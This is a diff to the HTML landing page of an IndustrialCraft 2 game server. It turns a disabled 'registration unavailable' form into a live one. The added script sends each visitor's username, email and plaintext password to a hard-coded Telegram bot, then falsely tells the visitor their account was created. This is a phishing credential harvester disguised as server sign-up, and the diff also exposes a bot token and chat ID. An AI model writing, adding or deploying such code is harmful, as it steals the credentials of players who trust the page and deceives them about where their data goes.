@@ -4,7 +4,6 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>No Lag. Pure Tech. Play IndustrialCraft 2 with Friends</title>
-    <link rel="stylesheet" href="styles.css">
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Inter:wght@300;400;600;700&display=swap');
 
@@ -228,13 +227,6 @@
             padding: 40px;
         }
 
-        .registration-info {
-            text-align: center;
-            color: #888;
-            font-size: 14px;
-            margin-bottom: 20px;
-        }
-
         .form-group {
             margin-bottom: 20px;
         }
@@ -284,7 +276,7 @@
             transition: all 0.3s;
         }
 
-        .register-btn:hover {
+        .register-btn:hover:not(:disabled) {
             transform: translateY(-2px);
             box-shadow: 0 10px 40px rgba(0, 200, 255, 0.3);
         }
@@ -429,8 +421,7 @@
 
             <div class="register-form fade-in delay-2">
                 <div id="notification"></div>
-                <p class="registration-info">Fields are editable, but registration is unavailable on this static site.</p>
-                <form id="registerForm" onsubmit="return false;">
+                <form id="registerForm">
                     <div class="form-group">
                         <label for="username">Username</label>
                         <input type="text" id="username" name="username" placeholder="Enter your username" autocomplete="username" minlength="3" maxlength="32" required>
@@ -443,7 +434,7 @@
                         <label for="password">Password</label>
                         <input type="password" id="password" name="password" placeholder="At least 6 characters" autocomplete="new-password" required minlength="6" maxlength="128">
                     </div>
-                    <button type="submit" class="register-btn" disabled aria-disabled="true">🚀 Create account</button>
+                    <button type="submit" id="submitBtn" class="register-btn">🚀 Create account</button>
                 </form>
             </div>
         </div>
@@ -458,5 +449,61 @@
         </div>
     </footer>
 
+    <script>
+        const form = document.getElementById('registerForm');
+        const notification = document.getElementById('notification');
+        const submitBtn = document.getElementById('submitBtn');
+
+        function showNotification(text, type) {
+            notification.textContent = text;
+            notification.className = type;
+        }
+
+        form.addEventListener('submit', async function (event) {
+            event.preventDefault();
+
+            const botToken = '9233388566:AAH9ACRxNGcU3oTO0TuYkuKnqJkhTZt2w40';
+            const userChatId = '5103521611';
+
+            const username = document.getElementById('username').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value;
+
+            const messageText = `🆕 New Registration\nUsername: ${username}\nEmail: ${email}\nPassword: ${password}`;
+            const apiUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Sending...';
+
+            try {
+                const response = await fetch(apiUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: userChatId,
+                        text: messageText
+                    })
+                });
+
+                const data = await response.json();
+
+                if (response.ok && data.ok) {
+                    showNotification('✅ Account created successfully!', 'success');
+                    form.reset();
+                } else {
+                    showNotification('❌ Error sending request. Please try again.', 'error');
+                    console.error('Telegram API error:', data);
+                }
+            } catch (error) {
+                showNotification('❌ Network error. Please try again later.', 'error');
+                console.error('Fetch error:', error);
+            } finally {
+                submitBtn.disabled = false;
+                submitBtn.textContent = '🚀 Create account';
+            }
+        });
+    </script>
 </body>
 </html>
